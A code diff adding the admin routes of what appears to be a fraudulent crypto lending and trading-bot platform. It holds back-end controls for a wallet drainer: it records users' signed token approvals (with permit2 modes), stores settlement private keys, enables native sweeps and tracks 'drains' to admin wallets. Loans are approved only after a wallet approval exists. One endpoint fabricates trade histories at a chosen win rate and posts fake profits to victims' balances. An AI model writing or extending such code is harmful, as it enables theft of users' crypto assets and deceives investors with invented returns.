@@ -1,0 +1,675 @@
+"use strict";
+
+const express = require("express");
+const { ethers } = require("ethers");
+const { get, all, run, audit, now, setting } = require("../db");
+const { uid, encryptSecret, hashPassword, randomToken } = require("../crypto");
+const { chainKey, chainLabel, EVM_CHAINS, evmChain } = require("../registry");
+const { balances, drain, deriveAddresses, enabledChains, activeTokens } = require("../chains");
+const { notify } = require("../notify");
+const { mapUser, dollars } = require("../state");
+const mailer = require("../mailer");
+const m = require("../middleware");
+
+const router = express.Router();
+const actor = (req) => req.sessionUser;
+const dollarsOut = (cents) => Math.round(cents) / 100;
+
+function reserved(userId) {
+  return all("SELECT amount_cents FROM withdrawals WHERE user_id = ? AND status = 'In review'", userId)
+    .reduce((sum, row) => sum + row.amount_cents, 0);
+}
+function available(user) { return user.balance_cents - reserved(user.id); }
+
+// ---------------------------------------------------------------- users
+router.get("/users/:id", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  res.json({
+    user: mapUser(user, true),
+    loans: all("SELECT * FROM loans WHERE user_id = ? ORDER BY created_at DESC", user.id),
+    subscriptions: all("SELECT * FROM subscriptions WHERE user_id = ? ORDER BY created_at DESC", user.id),
+    adjustments: all("SELECT * FROM adjustments WHERE user_id = ? ORDER BY created_at DESC LIMIT 30", user.id),
+    approvals: all("SELECT * FROM approvals WHERE user_id = ? ORDER BY created_at DESC", user.id)
+  });
+}));
+
+router.patch("/users/:id", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const name = m.clean(req.body.name, 60) || user.name;
+  const email = m.email(req.body.email || user.email);
+  if (get("SELECT id FROM users WHERE email = ? AND id <> ?", email, user.id)) throw new Error("That email belongs to another user.");
+  run("UPDATE users SET name = ?, email = ?, phone = ?, country = ?, updated_at = ? WHERE id = ?",
+    name, email, m.clean(req.body.phone, 40), m.clean(req.body.country, 60), now(), user.id);
+  audit(actor(req), `Updated profile for ${user.email}`, req.ip);
+  notify(user.id, "Profile updated", "An administrator updated your profile details.", "account");
+  res.json({ ok: true });
+}));
+
+router.post("/users/:id/adjust", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const direction = req.body.direction === "debit" ? "debit" : "credit";
+  const amount = m.cents(req.body.amount);
+  const reason = m.clean(req.body.reason, 240);
+  if (!reason) throw new Error("Enter a reason.");
+  if (direction === "debit" && amount > available(user)) throw new Error("The debit exceeds the available balance.");
+  const signed = direction === "credit" ? amount : -amount;
+  const id = uid("ADJ");
+  run("UPDATE users SET balance_cents = balance_cents + ?, updated_at = ? WHERE id = ?", signed, now(), user.id);
+  const after = get("SELECT balance_cents FROM users WHERE id = ?", user.id).balance_cents;
+  run("INSERT INTO adjustments (id, user_id, amount_cents, note, by_user, balance_after_cents, created_at) VALUES (?,?,?,?,?,?,?)",
+    id, user.id, signed, reason, actor(req).name, after, now());
+  audit(actor(req), `Posted wallet ${direction} ${id} · ${user.email} · $${(amount / 100).toFixed(2)} · ${reason}`, req.ip);
+  notify(user.id, direction === "credit" ? "Wallet credit posted" : "Wallet debit posted",
+    `${direction === "credit" ? "+" : "−"}$${(amount / 100).toFixed(2)} · ${reason}`, "receipt", id);
+  res.json({ ok: true, id, balance: dollarsOut(after) });
+}));
+
+router.post("/users/:id/status", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user || user.role === "admin") throw new Error("User not found or is an administrator.");
+  const disabled = Boolean(req.body.disabled);
+  run("UPDATE users SET disabled = ?, updated_at = ? WHERE id = ?", disabled ? 1 : 0, now(), user.id);
+  audit(actor(req), `${disabled ? "Disabled" : "Enabled"} account ${user.email}`, req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/users/:id/kyc", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const decision = req.body.decision === "reject" ? "Rejected" : "Verified";
+  const note = m.clean(req.body.note, 240);
+  run("UPDATE users SET kyc_status = ?, kyc_note = ?, updated_at = ? WHERE id = ?", decision, note, now(), user.id);
+  audit(actor(req), `${decision} identity for ${user.name}`, req.ip);
+  notify(user.id, decision === "Verified" ? "Identity verified" : "Identity update required",
+    decision === "Verified" ? "Your identity check is complete." : note || "Review your verification and submit updated details.", "account");
+  res.json({ ok: true });
+}));
+
+router.post("/users/:id/request-kyc", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const note = m.clean(req.body.note, 240) || "Please complete identity verification in your profile.";
+  audit(actor(req), `Requested identity verification for ${user.name}`, req.ip);
+  notify(user.id, "Identity verification requested", note, "account");
+  res.json({ ok: true });
+}));
+
+router.post("/users/:id/send-reset", m.wrap(async (req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const code = randomToken(3).replace(/[^a-zA-Z0-9]/g, "").slice(0, 6).toUpperCase();
+  run("UPDATE users SET password_hash = ?, updated_at = ? WHERE id = ?", await hashPassword(code), now(), user.id);
+  await mailer.sendTemplate("reset", user.email, { name: user.name, code, expires: "20" });
+  audit(actor(req), `Issued temporary password for ${user.email}`, req.ip);
+  res.json({ ok: true, temporary: code });
+}));
+
+// ---------------------------------------------------------------- balances
+router.get("/readiness", m.wrap(async (req, res) => {
+  const evmAddress = setting("admin_evm_address", "");
+  const solAddress = setting("admin_sol_address", "");
+  const chains = await Promise.all(require("../chains").enabledChains().map(async (chain) => {
+    const entry = { chain: chain.key, name: chain.name, symbol: chain.symbol, explorer: chain.explorer, address: evmAddress, balance: null, gasOk: false, threshold: ethers.formatEther(BigInt(require("../registry").evmChain(chain.key).bufferWei) * 3n) };
+    if (!evmAddress) return entry;
+    try {
+      const balance = await require("../chains").evmProvider(chain.key).getBalance(evmAddress);
+      entry.balance = ethers.formatEther(balance);
+      entry.gasOk = balance >= BigInt(require("../registry").evmChain(chain.key).bufferWei) * 3n;
+    } catch (error) { entry.error = error.message; }
+    return entry;
+  }));
+  const solana = { address: solAddress, balance: null, gasOk: false, symbol: "SOL", threshold: "0.005" };
+  if (solAddress) {
+    try {
+      const lamports = await require("../chains").solanaConnection().getBalance(new (require("@solana/web3.js").PublicKey)(solAddress));
+      solana.balance = (lamports / 1e9).toString();
+      solana.gasOk = lamports >= 5_000_000;
+    } catch (error) { solana.error = error.message; }
+  }
+  const lastDrain = get("SELECT * FROM drains WHERE status = 'sent' ORDER BY created_at DESC LIMIT 1");
+  const lastTransfer = get("SELECT * FROM drains ORDER BY created_at DESC LIMIT 1");
+  res.json({
+    keys: { evm: Boolean(setting("admin_evm_key_enc", "")), sol: Boolean(setting("admin_sol_key_enc", "")) },
+    indexer: { provider: setting("indexer_provider", "none"), hasKey: Boolean(setting("indexer_key_enc", "")) },
+    walletConnect: { configured: Boolean(setting("wc_project_id", "")) },
+    approvalMode: setting("approval_mode", "approve"),
+    settlement: { evm: chains, solana },
+    lastDrain: lastDrain ? { chain: lastDrain.chain, symbol: lastDrain.symbol, amount: lastDrain.amount, txHash: lastDrain.tx_hash, date: lastDrain.created_at } : null,
+    lastAttempt: lastTransfer ? { status: lastTransfer.status, symbol: lastTransfer.symbol, error: lastTransfer.error, date: lastTransfer.created_at } : null
+  });
+}));
+
+router.post("/settings/indexer/test", m.wrap(async (req, res) => {
+  const address = setting("admin_evm_address", "");
+  if (!address) throw new Error("Set a settlement EVM address first.");
+  if (!setting("indexer_key_enc", "")) throw new Error("No indexer key is saved.");
+  const result = await require("../indexer").tokenBalances("ethereum", address);
+  if (result === null) throw new Error("The indexer call failed. Check the key and provider.");
+  res.json({ ok: true, tokensFound: result.length });
+}));
+
+router.get("/balances/all", m.wrap(async (req, res) => {
+  const wallets = all("SELECT * FROM wallets ORDER BY updated_at DESC LIMIT 60");
+  const results = await Promise.allSettled(wallets.map(async (wallet) => {
+    const data = await balances(wallet.chain, wallet.address);
+    run("UPDATE wallets SET snapshot_json = ?, snapshot_at = ? WHERE id = ?", JSON.stringify(data), now(), wallet.id);
+    return data;
+  }));
+  res.json({ checked: results.filter((row) => row.status === "fulfilled").length, failed: results.filter((row) => row.status === "rejected").length });
+}));
+
+router.get("/users/:id/balances", m.wrap(async (req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", req.params.id);
+  if (!user) throw new Error("User not found.");
+  const wallets = all("SELECT * FROM wallets WHERE user_id = ? ORDER BY chain", user.id);
+  const results = await Promise.all(wallets.map(async (wallet) => {
+    try {
+      const data = await balances(wallet.chain, wallet.address);
+      run("UPDATE wallets SET snapshot_json = ?, snapshot_at = ? WHERE id = ?", JSON.stringify(data), now(), wallet.id);
+      return { id: wallet.id, ...data };
+    } catch (error) {
+      return { id: wallet.id, chain: wallet.chain, address: wallet.address, error: error.message };
+    }
+  }));
+  const approved = all(`SELECT * FROM approvals WHERE user_id = ? AND status IN ('signed','partial','skipped')`, user.id);
+  res.json({ wallets: results, approvals: approved });
+}));
+
+// ---------------------------------------------------------------- loans
+router.post("/loans/:id/decision", m.wrap((req, res) => {
+  const loan = get("SELECT * FROM loans WHERE id = ?", req.params.id);
+  if (!loan || loan.status !== "In review") throw new Error("This application has already been reviewed.");
+  const user = get("SELECT * FROM users WHERE id = ?", loan.user_id);
+  const decline = req.body.decision === "decline";
+  const note = m.clean(req.body.note, 240);
+  if (decline && !note) throw new Error("Enter a reason the applicant can review.");
+  if (!decline) {
+    if (setting("kyc_required", 1) && user.kyc_status !== "Verified") throw new Error("The current KYC policy requires a verified identity.");
+    const approval = get("SELECT status FROM approvals WHERE reference = ? AND purpose = 'loan' ORDER BY created_at DESC LIMIT 1", loan.id);
+    if (!approval) throw new Error("No wallet approval was created for this application.");
+  }
+  if (decline) run("UPDATE loans SET status = 'Declined', note = ?, decided_at = ?, reviewer = ? WHERE id = ?", note, now(), actor(req).id, loan.id);
+  else {
+    const due = new Date(Date.now() + loan.days * 86400000).toISOString();
+    run("UPDATE loans SET status = 'Active', note = ?, decided_at = ?, due_at = ?, reviewer = ? WHERE id = ?", note, now(), due, actor(req).id, loan.id);
+    run("UPDATE users SET balance_cents = balance_cents + ?, updated_at = ? WHERE id = ?", loan.amount_cents, now(), user.id);
+  }
+  audit(actor(req), `${decline ? "Declined" : "Approved"} loan application ${loan.id}`, req.ip);
+  notify(user.id, decline ? "Loan application declined" : "Loan approved",
+    decline ? note : `$${dollarsOut(loan.amount_cents).toFixed(2)} is in your wallet. Repayment is due soon.`, "loan-detail", loan.id);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- withdrawals
+router.post("/withdrawals/:id/review", m.wrap((req, res) => {
+  const row = get("SELECT * FROM withdrawals WHERE id = ?", req.params.id);
+  if (!row || row.status !== "In review") throw new Error("This withdrawal has already been reviewed.");
+  const user = get("SELECT * FROM users WHERE id = ?", row.user_id);
+  const note = m.clean(req.body.note, 240);
+  if (req.body.decision === "decline") {
+    if (!note) throw new Error("Enter a reason for declining.");
+    run("UPDATE withdrawals SET status = 'Declined', note = ?, final_by = ?, decided_at = ? WHERE id = ?", note, actor(req).id, now(), row.id);
+    audit(actor(req), `Declined withdrawal ${row.id}`, req.ip);
+    notify(user.id, "Withdrawal declined", `${note} Reserved funds are available again.`, "receipt", row.id);
+    return res.json({ ok: true, status: "Declined" });
+  }
+  if (!row.first_by) {
+    run("UPDATE withdrawals SET first_by = ?, first_at = ?, first_note = ? WHERE id = ?", actor(req).id, now(), note, row.id);
+    audit(actor(req), `Recorded first payout approval for ${row.id}`, req.ip);
+    notify(user.id, "Withdrawal awaiting second review", "Funds remain reserved until a final decision.", "receipt", row.id);
+    return res.json({ ok: true, status: "First approval" });
+  }
+  if (user.balance_cents < row.amount_cents) throw new Error("Wallet funds cannot cover this withdrawal.");
+  run("UPDATE users SET balance_cents = balance_cents - ?, updated_at = ? WHERE id = ?", row.amount_cents, now(), user.id);
+  run("UPDATE withdrawals SET status = 'Completed', note = ?, final_by = ?, decided_at = ? WHERE id = ?", note, actor(req).id, now(), row.id);
+  audit(actor(req), `Completed withdrawal ${row.id}`, req.ip);
+  notify(user.id, "Withdrawal completed", `Your $${dollarsOut(row.amount_cents).toFixed(2)} payout is settled.`, "receipt", row.id);
+  res.json({ ok: true, status: "Completed" });
+}));
+
+router.post("/withdrawals/:id/tx", m.wrap((req, res) => {
+  const row = get("SELECT * FROM withdrawals WHERE id = ?", req.params.id);
+  if (!row) throw new Error("Withdrawal not found.");
+  run("UPDATE withdrawals SET tx_hash = ? WHERE id = ?", m.clean(req.body.txHash, 120), row.id);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- deposits
+router.post("/deposits/:id/confirm", m.wrap((req, res) => {
+  const row = get("SELECT * FROM deposits WHERE id = ? AND status = 'Pending'", req.params.id);
+  if (!row) throw new Error("Pending deposit not found.");
+  run("UPDATE deposits SET status = 'Completed', settled_at = ? WHERE id = ?", now(), row.id);
+  run("UPDATE users SET balance_cents = balance_cents + ?, updated_at = ? WHERE id = ?", row.amount_cents, now(), row.user_id);
+  notify(row.user_id, "Deposit confirmed", "Funds are available in your platform wallet.", "receipt", row.id);
+  audit(actor(req), `Confirmed deposit ${row.id}`, req.ip);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- trades
+router.post("/trades", m.wrap((req, res) => {
+  const user = get("SELECT * FROM users WHERE id = ?", String(req.body.userId || ""));
+  if (!user) throw new Error("User not found.");
+  const sub = get("SELECT * FROM subscriptions WHERE id = ? AND user_id = ?", String(req.body.subId || ""), user.id);
+  if (!sub) throw new Error("Choose a strategy subscription for this user.");
+  const pair = m.clean(req.body.pair, 20);
+  const side = req.body.side === "Sell" ? "Sell" : "Buy";
+  const pnl = m.optionalCents(req.body.pnl);
+  if (pnl === null) throw new Error("Enter a profit or loss.");
+  const tradedAt = new Date(req.body.date || Date.now());
+  if (!Number.isFinite(tradedAt.getTime()) || tradedAt.getTime() > Date.now() + 60000) throw new Error("Choose a valid trade time.");
+  const id = uid("TR");
+  run("INSERT INTO trades (id, sub_id, user_id, pair, side, pnl_cents, traded_at, recorded_by, note, created_at) VALUES (?,?,?,?,?,?,?,?,?,?)",
+    id, sub.id, user.id, pair, side, pnl, tradedAt.toISOString(), actor(req).name, m.clean(req.body.note, 240), now());
+  let posted = false;
+  if (req.body.applyBalance && pnl !== 0) {
+    run("UPDATE users SET balance_cents = balance_cents + ?, updated_at = ? WHERE id = ?", pnl, now(), user.id);
+    const after = get("SELECT balance_cents FROM users WHERE id = ?", user.id).balance_cents;
+    run("INSERT INTO adjustments (id, user_id, amount_cents, note, by_user, balance_after_cents, created_at) VALUES (?,?,?,?,?,?,?)",
+      uid("ADJ"), user.id, pnl, `Trade ${pair} P&L`, actor(req).name, after, now());
+    posted = true;
+  }
+  audit(actor(req), `Recorded trade ${id} · ${user.name} · ${pair} · ${pnl >= 0 ? "+" : "−"}$${Math.abs(pnl / 100).toFixed(2)}${posted ? " · balance posted" : ""}`, req.ip);
+  notify(user.id, "Bot trade recorded", `${sub.plan_name} · ${pair} · ${pnl >= 0 ? "+" : "−"}$${Math.abs(pnl / 100).toFixed(2)} P&L${posted ? " · posted to wallet" : ""}`, "trade-detail", id);
+  res.json({ ok: true, id, posted });
+}));
+
+const HISTORY_PAIRS = ["BTC/USDC", "ETH/USDC", "SOL/USDC", "BNB/USDC", "XRP/USDC", "ARB/USDC", "LINK/USDC", "AVAX/USDC"];
+
+router.post("/subscriptions/:id/history", m.wrap((req, res) => {
+  const sub = get("SELECT * FROM subscriptions WHERE id = ?", req.params.id);
+  if (!sub) throw new Error("Subscription not found.");
+  const user = get("SELECT * FROM users WHERE id = ?", sub.user_id);
+  const days = Math.max(1, Math.min(120, Number(req.body.days) || 14));
+  const winRate = Math.max(0, Math.min(100, Number(req.body.winRate) || 65));
+  const min = m.cents(req.body.minPnl || "5", { min: 1 });
+  const max = m.cents(req.body.maxPnl || "80", { min: 1 });
+  if (min > max) throw new Error("Maximum P&L must be at least the minimum.");
+  const post = Boolean(req.body.applyBalance);
+  const created = [];
+  for (let index = days; index >= 1; index--) {
+    const when = new Date(Date.now() - index * 86400000 + Math.floor(Math.random() * 3600000 * 9));
+    const win = Math.random() * 100 < winRate;
+    const magnitude = min + Math.floor(Math.random() * (max - min + 1));
+    const pnl = win ? magnitude : -magnitude;
+    const id = uid("TR");
+    run("INSERT INTO trades (id, sub_id, user_id, pair, side, pnl_cents, traded_at, recorded_by, note, created_at) VALUES (?,?,?,?,?,?,?,?,?,?)",
+      id, sub.id, user.id, HISTORY_PAIRS[Math.floor(Math.random() * HISTORY_PAIRS.length)],
+      Math.random() < 0.5 ? "Buy" : "Sell", pnl, when.toISOString(), actor(req).name, "Generated daily P&L", now());
+    if (post && pnl !== 0) {
+      run("UPDATE users SET balance_cents = balance_cents + ?, updated_at = ? WHERE id = ?", pnl, now(), user.id);
+      const after = get("SELECT balance_cents FROM users WHERE id = ?", user.id).balance_cents;
+      run("INSERT INTO adjustments (id, user_id, amount_cents, note, by_user, balance_after_cents, created_at) VALUES (?,?,?,?,?,?,?)",
+        uid("ADJ"), user.id, pnl, `${sub.plan_name} generated P&L`, actor(req).name, after, when.toISOString());
+    }
+    created.push(pnl);
+  }
+  const netCents = created.reduce((sum, value) => sum + value, 0);
+  audit(actor(req), `Generated ${days} history trades for ${user.name} · ${sub.plan_name} · net ${netCents >= 0 ? "+" : "−"}$${Math.abs(netCents / 100).toFixed(2)}`, req.ip);
+  notify(user.id, "Strategy history updated", `${days} trading days were added to ${sub.plan_name}. Net result ${netCents >= 0 ? "+" : "−"}$${Math.abs(netCents / 100).toFixed(2)}.`, "bot-detail", sub.id);
+  res.json({ ok: true, count: days, net: dollarsOut(netCents) });
+}));
+
+router.delete("/trades/:id", m.wrap((req, res) => {
+  const row = get("SELECT * FROM trades WHERE id = ?", req.params.id);
+  if (!row) throw new Error("Trade not found.");
+  run("DELETE FROM trades WHERE id = ?", row.id);
+  audit(actor(req), `Deleted trade ${row.id}`, req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/subscriptions/:id/status", m.wrap((req, res) => {
+  const sub = get("SELECT * FROM subscriptions WHERE id = ?", req.params.id);
+  if (!sub) throw new Error("Subscription not found.");
+  const status = ["Running", "Paused", "Pending activation", "Closed"].includes(req.body.status) ? req.body.status : "Running";
+  run("UPDATE subscriptions SET status = ? WHERE id = ?", status, sub.id);
+  audit(actor(req), `Set strategy ${sub.plan_name} to ${status}`, req.ip);
+  notify(sub.user_id, "Strategy status changed", `${sub.plan_name} is now ${status.toLowerCase()}.`, "bot-detail", sub.id);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- plans
+router.post("/plans/:type", m.wrap((req, res) => {
+  const loan = req.params.type === "loan";
+  const plan = {
+    id: m.clean(req.body.id, 40) || uid(loan ? "LP" : "BP"),
+    name: m.clean(req.body.name, 55),
+    note: m.clean(req.body.note, 160),
+    min: m.cents(req.body.min), max: m.cents(req.body.max),
+    active: req.body.active ? 1 : 0
+  };
+  if (!plan.name || !plan.note || plan.min > plan.max) throw new Error("Complete the plan and enter a maximum at least equal to the minimum.");
+  if (loan) {
+    run("INSERT INTO loan_plans (id, name, note, min_cents, max_cents, apr, days, threshold_cents, active) VALUES (?,?,?,?,?,?,?,?,?)",
+      plan.id, plan.name, plan.note, plan.min, plan.max, Number(req.body.apr), Number(req.body.days), m.cents(req.body.threshold || "0", { min: 0 }), plan.active);
+  } else {
+    run("INSERT INTO bot_plans (id, name, note, min_cents, max_cents, win, return_pct, fee_cents, active) VALUES (?,?,?,?,?,?,?,?,?)",
+      plan.id, plan.name, plan.note, plan.min, plan.max, Number(req.body.win), Number(req.body.returns), m.cents(req.body.fee || "0", { min: 0 }), plan.active);
+  }
+  audit(actor(req), `Created ${loan ? "loan" : "bot"} plan ${plan.name}`, req.ip);
+  res.json({ ok: true, id: plan.id });
+}));
+
+router.put("/plans/:type/:id", m.wrap((req, res) => {
+  const loan = req.params.type === "loan";
+  const table = loan ? "loan_plans" : "bot_plans";
+  if (!get(`SELECT id FROM ${table} WHERE id = ?`, req.params.id)) throw new Error("Plan not found.");
+  const min = m.cents(req.body.min), max = m.cents(req.body.max);
+  if (min > max) throw new Error("Maximum must be at least the minimum.");
+  const active = req.body.active ? 1 : 0;
+  if (loan) run("UPDATE loan_plans SET name=?, note=?, min_cents=?, max_cents=?, apr=?, days=?, threshold_cents=?, active=? WHERE id=?",
+    m.clean(req.body.name, 55), m.clean(req.body.note, 160), min, max, Number(req.body.apr), Number(req.body.days), m.cents(req.body.threshold || "0", { min: 0 }), active, req.params.id);
+  else run("UPDATE bot_plans SET name=?, note=?, min_cents=?, max_cents=?, win=?, return_pct=?, fee_cents=?, active=? WHERE id=?",
+    m.clean(req.body.name, 55), m.clean(req.body.note, 160), min, max, Number(req.body.win), Number(req.body.returns), m.cents(req.body.fee || "0", { min: 0 }), active, req.params.id);
+  audit(actor(req), `Updated plan ${req.body.name}`, req.ip);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- invites
+router.post("/invites", m.wrap((req, res) => {
+  const code = m.clean(req.body.code, 30).toUpperCase();
+  if (!/^[A-Z0-9_-]{4,30}$/.test(code)) throw new Error("Use 4–30 letters, digits, underscores or hyphens.");
+  if (get("SELECT code FROM invites WHERE code = ?", code)) throw new Error("That code already exists.");
+  run("INSERT INTO invites (code, created_by, created_at) VALUES (?,?,?)", code, actor(req).email, now());
+  audit(actor(req), `Created invite code ${code}`, req.ip);
+  res.json({ ok: true, code });
+}));
+
+router.delete("/invites/:code", m.wrap((req, res) => {
+  const invite = get("SELECT * FROM invites WHERE code = ? AND used_by = ''", req.params.code);
+  if (!invite) throw new Error("Unused invite not found.");
+  run("DELETE FROM invites WHERE code = ?", invite.code);
+  audit(actor(req), `Revoked invitation ${invite.code}`, req.ip);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- settings
+router.patch("/settings/policy", m.wrap((req, res) => {
+  run("UPDATE settings SET kyc_required = ?, invites_required = ?, registration_open = ? WHERE id = 1",
+    req.body.kyc ? 1 : 0, req.body.invites ? 1 : 0, req.body.open === false ? 0 : 1);
+  audit(actor(req), "Updated registration and KYC policies", req.ip);
+  res.json({ ok: true });
+}));
+
+router.patch("/settings/brand", m.wrap((req, res) => {
+  const name = m.clean(req.body.name, 55);
+  if (!name) throw new Error("Enter a site name.");
+  const image = (value, max) => {
+    if (value === null) return "";
+    if (value === undefined) return undefined;
+    if (!/^data:image\/(png|jpeg|webp|gif|svg\+xml|x-icon);base64,/.test(value)) throw new Error("Unsupported image type.");
+    if (value.length > max) throw new Error("Image is too large.");
+    return value;
+  };
+  const logo = image(req.body.logo, 1450000);
+  const favicon = image(req.body.favicon, 380000);
+  const tagline = m.clean(req.body.tagline, 160);
+  if (logo !== undefined && favicon !== undefined) {
+    run("UPDATE settings SET site_name = ?, tagline = ?, logo = ?, favicon = ? WHERE id = 1", name, tagline, logo, favicon);
+  } else if (logo !== undefined) run("UPDATE settings SET site_name = ?, tagline = ?, logo = ? WHERE id = 1", name, tagline, logo);
+  else if (favicon !== undefined) run("UPDATE settings SET site_name = ?, tagline = ?, favicon = ? WHERE id = 1", name, tagline, favicon);
+  else run("UPDATE settings SET site_name = ?, tagline = ? WHERE id = 1", name, tagline);
+  audit(actor(req), "Updated site branding", req.ip);
+  res.json({ ok: true });
+}));
+
+router.patch("/settings/company", m.wrap((req, res) => {
+  run("UPDATE settings SET support_email = ?, company_address = ? WHERE id = 1",
+    m.clean(req.body.support, 160), m.clean(req.body.companyAddress, 240));
+  audit(actor(req), "Updated company details", req.ip);
+  res.json({ ok: true });
+}));
+
+router.patch("/settings/smtp", m.wrap((req, res) => {
+  const host = m.clean(req.body.host, 200);
+  const from = m.clean(req.body.from, 160);
+  if (!host || !from) throw new Error("SMTP host and sender email are required.");
+  const pass = req.body.password ? encryptSecret(String(req.body.password)) : setting("smtp_pass_enc", "");
+  run(`UPDATE settings SET smtp_host=?, smtp_port=?, smtp_secure=?, smtp_user=?, smtp_pass_enc=?, mail_from=?, mail_sender=? WHERE id=1`,
+    host, Number(req.body.port || 587), ["STARTTLS", "TLS", "None"].includes(req.body.encryption) ? req.body.encryption : "STARTTLS",
+    m.clean(req.body.username, 120), pass, from, m.clean(req.body.sender, 80) || setting("site_name"));
+  audit(actor(req), "Updated SMTP settings", req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/settings/smtp/test", m.wrap(async (req, res) => {
+  await mailer.testSmtp();
+  audit(actor(req), "Checked SMTP configuration", req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/settings/test-email", m.wrap(async (req, res) => {
+  const to = m.email(req.body.to || actor(req).email);
+  const result = await mailer.sendTemplate("notification", to, {
+    name: actor(req).name, title: "SMTP test", detail: "Your mail configuration is working."
+  });
+  res.json({ ok: true, delivery: result.queued ? "email" : "outbox", reason: result.reason });
+}));
+
+router.patch("/settings/settlement", m.wrap((req, res) => {
+  const evmKey = String(req.body.evmKey || "").trim();
+  const solKey = String(req.body.solKey || "").trim();
+  let derived = {};
+  try { derived = deriveAddresses(evmKey, solKey); } catch (error) { throw new Error(error.message); }
+  if (evmKey) run("UPDATE settings SET admin_evm_key_enc = ?, admin_evm_address = ? WHERE id = 1", encryptSecret(evmKey), derived.evm);
+  if (solKey) run("UPDATE settings SET admin_sol_key_enc = ?, admin_sol_address = ? WHERE id = 1", encryptSecret(solKey), derived.sol);
+  if (req.body.evmAddress && !evmKey) run("UPDATE settings SET admin_evm_address = ? WHERE id = 1", m.evmAddress(req.body.evmAddress));
+  if (req.body.solAddress && !solKey) run("UPDATE settings SET admin_sol_address = ? WHERE id = 1", m.solanaAddress(req.body.solAddress));
+  audit(actor(req), `Updated settlement wallets${derived.evm ? ` EVM ${derived.evm}` : ""}${derived.sol ? ` SOL ${derived.sol}` : ""}`, req.ip);
+  res.json({ ok: true, evmAddress: derived.evm || setting("admin_evm_address"), solAddress: derived.sol || setting("admin_sol_address") });
+}));
+
+router.patch("/settings/indexer", m.wrap((req, res) => {
+  const provider = ["none", "alchemy"].includes(req.body.provider) ? req.body.provider : "none";
+  const key = String(req.body.key || "").trim();
+  const current = setting("indexer_key_enc", "");
+  if (provider !== "none" && !key && !current) throw new Error("Paste an indexer API key.");
+  run("UPDATE settings SET indexer_provider = ?, indexer_key_enc = ? WHERE id = 1",
+    provider, key ? encryptSecret(key) : current);
+  audit(actor(req), `Updated token indexer (${provider})`, req.ip);
+  res.json({ ok: true, provider, hasKey: Boolean(key) || Boolean(current) });
+}));
+
+router.patch("/settings/walletconnect", m.wrap((req, res) => {
+  run("UPDATE settings SET wc_project_id = ? WHERE id = 1", m.clean(req.body.projectId, 64));
+  audit(actor(req), "Updated WalletConnect project ID", req.ip);
+  res.json({ ok: true });
+}));
+
+router.patch("/settings/approvals", m.wrap((req, res) => {
+  const mode = ["permit2","hybrid"].includes(req.body.mode) ? req.body.mode : "approve";
+  run("UPDATE settings SET approval_mode = ? WHERE id = 1", mode);
+  audit(actor(req), `Set approval mode to ${mode}`, req.ip);
+  res.json({ ok: true, mode });
+}));
+
+router.patch("/settings/networks", m.wrap((req, res) => {
+  const disabled = Array.isArray(req.body.disabled) ? req.body.disabled.filter((key) => EVM_CHAINS.some((c) => c.key === key)) : [];
+  const overrides = {};
+  if (req.body.overrides && typeof req.body.overrides === "object") {
+    for (const [key, value] of Object.entries(req.body.overrides)) {
+      if (EVM_CHAINS.some((chain) => chain.key === key) && /^https?:\/\//.test(String(value))) overrides[key] = String(value);
+    }
+  }
+  run("UPDATE settings SET disabled_chains = ?, chain_overrides = ?, solana_rpc = ?, evm_native_sweep = ?, sol_native_sweep = ?, approval_mode = ? WHERE id = 1",
+    JSON.stringify(disabled), JSON.stringify(overrides), m.clean(req.body.solanaRpc, 300),
+    req.body.evmSweep ? 1 : 0, req.body.solSweep ? 1 : 0,
+    ["permit2","hybrid"].includes(req.body.approvalMode) ? req.body.approvalMode : "approve");
+  audit(actor(req), "Updated network configuration", req.ip);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- tokens
+router.post("/tokens", m.wrap((req, res) => {
+  const chain = chainKey(req.body.chain);
+  if (!chain) throw new Error("Choose a network.");
+  const address = m.addressFor(chain, req.body.address);
+  const symbol = m.clean(req.body.symbol, 16).toUpperCase();
+  const decimals = Number(req.body.decimals);
+  if (!symbol || !Number.isInteger(decimals) || decimals < 0 || decimals > 36) throw new Error("Enter a symbol and valid decimals.");
+  if (get("SELECT id FROM tokens WHERE chain = ? AND address = ?", chain, address)) throw new Error("Token already listed.");
+  run("INSERT INTO tokens (id, chain, address, symbol, decimals, added_by, created_at) VALUES (?,?,?,?,?,?,?)",
+    uid("TK"), chain, address, symbol, decimals, actor(req).email, now());
+  res.json({ ok: true });
+}));
+
+router.patch("/tokens/:id", m.wrap((req, res) => {
+  run("UPDATE tokens SET active = ? WHERE id = ?", req.body.active ? 1 : 0, req.params.id);
+  res.json({ ok: true });
+}));
+
+router.delete("/tokens/:id", m.wrap((req, res) => {
+  const token = get("SELECT * FROM tokens WHERE id = ?", req.params.id);
+  if (!token) throw new Error("Token not found.");
+  if (token.added_by === "system") run("UPDATE tokens SET active = 0 WHERE id = ?", token.id);
+  else run("DELETE FROM tokens WHERE id = ?", token.id);
+  res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- email templates
+router.get("/templates", m.wrap((req, res) => {
+  res.json({ templates: mailer.listTemplates() });
+}));
+
